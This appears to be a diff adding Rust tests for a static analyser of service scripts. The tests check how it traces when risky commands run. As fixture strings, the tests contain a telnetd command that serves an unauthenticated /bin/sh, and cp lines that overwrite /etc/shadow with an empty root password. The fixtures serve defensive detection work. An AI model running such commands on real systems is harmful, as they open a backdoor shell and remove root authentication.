+        ("[[ 11 =~ ^-?1$ ]] && DO", ""),
+        ("a=v1.20; [[ $a =~ ^v[0-9]+\\.[0-9]+$ ]] && DO", "each time"),
+        ("a=v1x20; [[ $a =~ ^v[0-9]+\\.[0-9]+$ ]] && DO", ""),
+        ("[[ abc =~ b|x ]] && DO", "each time"),
+        (
+            "[[ abc =~ \"b\" ]] && DO",
+            "only where `[[ abc =~ \"b\" ]]` succeeds",
+        ),
+        (
+            "[[ abc =~ $1 ]] && DO",
+            "only where `[[ abc =~ $1 ]]` succeeds",
+        ),
+        (
+            "[[ $(cat /run/x) =~ ^a ]] && DO",
+            "only where `[[ $(cat /run/x) =~ ^a ]]` succeeds",
+        ),
+    ] {
+        assert_eq!(told(question), wanted, "{question}");
+    }
+}
+
+/// What a script does that starts itself again, as one that waits for others or
+/// goes into a room of its own does.
+#[test]
+fn a_script_that_starts_itself_again_is_read_with_what_it_is_told() {
+    let told = |body: &str| {
+        let little = a_service_with("", body);
+        for tool in ["flock", "readlink", "basename", "dirname"] {
+            little.file(&format!("/usr/bin/{tool}"), 0o755, linked().bytes());
+        }
+        told_of(&little)
+    };
+    for body in [
+        "[ \"$1\" = inner ] || exec \"$0\" inner\ntelnetd -l /bin/sh",
+        "if [ \"$1\" != inner ]; then $0 inner; exit; fi\ntelnetd -l /bin/sh",
+        "case \"$1\" in inner) telnetd -l /bin/sh;; *) sh \"$0\" inner;; esac",
+        "[ \"$1\" = inner ] || exec flock /run/own \"$0\" inner\ntelnetd -l /bin/sh",
+        "me=$(readlink -f \"$0\"); [ \"$1\" = inner ] || exec $me inner\ntelnetd -l /bin/sh",
+        "[ \"$1\" = inner ] || exec \"$(dirname \"$0\")/$(basename \"$0\")\" inner\ntelnetd -l /bin/sh",
+    ] {
+        assert_eq!(told(body), "each time", "{body}");
+    }
+    // One that never comes to it, and one that never ends.
+    assert_eq!(told("[ \"$1\" = 0 ] && telnetd -l /bin/sh\n\"$0\" 1"), "");
+    assert_eq!(told("\"$0\" \"$@\" x\n[ $# = 200 ] && true"), "");
+}
+
+/// What one script leaves open at another time than at the start costs no answer,
+/// and is one sentence, however many of its commands do.
+#[test]
+fn what_one_script_leaves_open_at_another_time_is_said_once() {
+    let line = |to: usize| format!("/usr/sbin/growit /etc /srv/{to}\n");
+    let lines: String = (0..5).map(line).collect();
+    let little = a_service_with("ExecStop=/usr/sbin/copies\n", "true");
+    little
+        .file("/usr/sbin/growit", 0o755, linked().bytes())
+        .file("/usr/sbin/copies", 0o755, format!("#!/bin/sh\n{lines}"));
+    let said = little.limits();
+    let said: Vec<_> = said.iter().filter(|one| one.contains("growit")).collect();
+    let rules = little.look(None);
+    assert_eq!(of(&rules, "one-root-account").outcome, Outcome::Pass);
+    assert_eq!(said.len(), 1, "{said:?}");
+    let ends = "4 more commands of it leave it as open.";
+    assert!(said[0].ends_with(ends), "{said:?}");
+}
+
+/// As the scripts of Debian do that have a frame: the frame reads them again, and
+/// they know by then that they are in one.
+#[test]
+fn a_script_that_its_frame_reads_again_comes_to_an_end() {
+    let of = |first: &str, frame: &str| {
+        let body = format!("{first}\ndo_it() {{ telnetd -l /bin/sh; }}");
+        let little = a_service_with("", &body);
+        little.file("/usr/lib/more", 0o644, "[ -e /run/x ] && . /run/x\n");
+        little.file("/usr/lib/frame", 0o644, frame);
+        let limits = little.limits().join("\n");
+        assert!(!limits.contains("more commands in it"), "{first}: {limits}");
+        told_of(&little)
+    };
+    let whole = "name=\"$1\"\nshift\n. /usr/lib/more\n. \"$name\"\ndo_it\n";
+    let first = "if [ true != \"$FRAMED\" ]; then\n  \
+                 set \"$0\" \"$@\"; FRAMED=true . /usr/lib/frame\nfi";
+    let said = of(first, whole);
+    assert!(said == "each time" || said.contains("$FRAMED"), "{said}");
+    // Whoever does not know it is read again and again, and that ends as well.
+    of(
+        "set \"$0\"; . /usr/lib/frame",
+        "[ -e /run/y ] && . \"$1\"\ndo_it\n",
+    );
+}
+
+/// Started by way of a link it has another name, and does something else.
+#[test]
+fn what_a_script_does_goes_by_its_name() {
+    let by = |starts: &str, body: &str| {
+        let little = a_service_with("", starts);
+        for tool in ["basename", "dirname", "readlink"] {
+            little.file(&format!("/usr/bin/{tool}"), 0o755, linked().bytes());
+        }
+        little.file("/usr/lib/own/all", 0o755, format!("#!/bin/sh\n{body}\n"));
+        little.file(
+            "/usr/lib/own/more",
+            0o644,
+            "more() { telnetd -l /bin/sh; }\n",
+        );
+        little.link("/usr/bin/one", "/usr/lib/own/all");
+        told_of(&little)
+    };
+    let (link, itself) = ("/usr/bin/one", "/usr/lib/own/all");
+    for body in [
+        "case \"$0\" in */one) telnetd -l /bin/sh;; esac",
+        "case \"${0##*/}\" in one) telnetd -l /bin/sh;; all) true;; esac",
+        "[ \"$(basename \"$0\")\" = one ] && telnetd -l /bin/sh",
+        "if [ \"$0\" = /usr/lib/own/all ]; then true; else telnetd -l /bin/sh; fi",
+    ] {
+        for starts in [
+            link,
+            "one",
+            "sh /usr/bin/one x",
+            "nice -n 5 one",
+            "cd /; exec one",
+        ] {
+            assert_eq!(by(starts, body), "each time", "{starts}: {body}");
+        }
+        assert_eq!(by(itself, body), "", "{body}");
+        // Whichever comes first.
+        for both in [[link, itself], [itself, link]] {
+            assert_eq!(by(&both.join("\n"), body), "each time", "{both:?}: {body}");
+        }
+        // Here nobody says which name it is.
+        let said = by("cd /usr/bin; sh ./one", body);
+        assert!(!said.is_empty(), "{body}: {said}");
+    }
+    // What lies beside it is read in.
+    let beside = ". \"$(dirname \"$0\")/more\"; more";
+    assert_eq!(by(itself, beside), "each time");
+    assert_eq!(by(link, beside), "");
+    let beside = ". \"$(dirname \"$(readlink -f \"$0\")\")/more\"; more";
+    assert_eq!(by(link, beside), "each time");
+    // Where the path can be another one, that may be there.
+    let of = |body: &str| told_of(&a_service_with("", body));
+    let other = "x=/usr/lib/none; [ -e /run/y ] && x=$(cat /run/y); . $x";
+    let said = of(&format!("{other}\n[ -n \"$own\" ] && telnetd -l /bin/sh"));
+    assert!(said.starts_with("only where"), "{said}");
+}
+
+/// What a script makes of a text that nobody knows here stays with it, unless that
+/// text may export something: another script that it starts gets nothing of it.
+#[test]
+fn a_text_that_only_sets_variables_gives_nothing_to_others() {
+    let with = |body: &str, name: &str| {
+        let little = a_service_with("", &format!("{}\n/usr/bin/two", body.replace("NAME", name)));
+        little.file(
+            "/usr/bin/two",
+            0o755,
+            format!("#!/bin/sh\n[ -n \"${name}\" ] && telnetd -l /bin/sh\n"),
+        );
+        told_of(&little)
+    };
+    for body in [
+        "while read -r line; do eval \"$line\"; done < /run/x",
+        "again=$(shopt -p dotglob); shopt -s dotglob; eval \"$again\"",
+        "eval \"$(set +o)\"",
+        "NAME=1",
+    ] {
+        assert_eq!(with(body, "UNPACK"), "", "{body}");
+        assert_eq!(with(body, "unpack"), "", "{body}");
+    }
+    // One in small letters is for the script itself.
+    for body in ["eval \"$(cat /run/x)\"", ". /run/x", "export $(cat /run/x)"] {
+        let only = "only where `[ -n \"$UNPACK\" ]` succeeds";
+        assert_eq!(with(body, "UNPACK"), only, "{body}");
+        assert_eq!(with(body, "unpack"), "", "{body}");
+    }
+    let only = "only where `[ -n \"$unpack\" ]` succeeds";
+    assert_eq!(with("set -a; . /run/x", "unpack"), only);
+    for name in ["unpack", "UNPACK"] {
+        assert_eq!(with("export NAME=1", name), "each time");
+    }
+}
+
+/// Behind a question whether something is in a variable it is not empty: a path that
+/// begins with it is none at the root.
+#[test]
+fn where_something_is_in_a_variable_it_is_not_empty() {
+    let maybe = "x=\n[ -e /run/x ] && x=/run/there\n";
+    let fares = |body: &str| {
+        let little = a_service_with("", &format!("{maybe}{body}"));
+        little.file("/etc/shadow", 0o640, "root:*:1::::::\n").file(
+            "/srv/a",
+            0o640,
+            "root::1::::::\n",
+        );
+        with(&little, "no-empty-password")
+    };
+    for body in [
+        "[ -n \"$x\" ] && cp /srv/a \"$x/etc/shadow\"",
+        "if [ -n \"$x\" ]; then cp /srv/a \"$x/etc/shadow\"; fi",
+        "if [ -z \"$x\" ]; then true; else cp /srv/a \"$x/etc/shadow\"; fi",
+        "[ -z \"$x\" ] || cp /srv/a \"$x/etc/shadow\"",
+        "if [[ -e /run/y && $x ]]; then cp /srv/a \"$x/etc/shadow\"; fi",
+        "test \"$x\" && [ -e /run/y ] && cp /srv/a \"$x/etc/shadow\"",
+        "if [ ! -e /run/y ] && [ -n \"$x\" ]; then cp /srv/a \"$x/etc/shadow\"; fi",
+    ] {
+        assert_eq!(fares(body), ["pass"], "{body}");
+    }
+    for body in [
+        "cp /srv/a \"$x/etc/shadow\"",
+        "[ -n \"$x\" ] || cp /srv/a \"$x/etc/shadow\"",
+        "if [ -n \"$x\" ]; then true; fi; cp /srv/a \"$x/etc/shadow\"",
+        "if [ -n \"$x\" ] || [ -e /run/y ]; then cp /srv/a \"$x/etc/shadow\"; fi",
+        "if [ -n \"$x\" ]; then x=; cp /srv/a \"$x/etc/shadow\"; fi",
+    ] {
+        assert_ne!(fares(body), ["pass"], "{body}");
+    }
 }
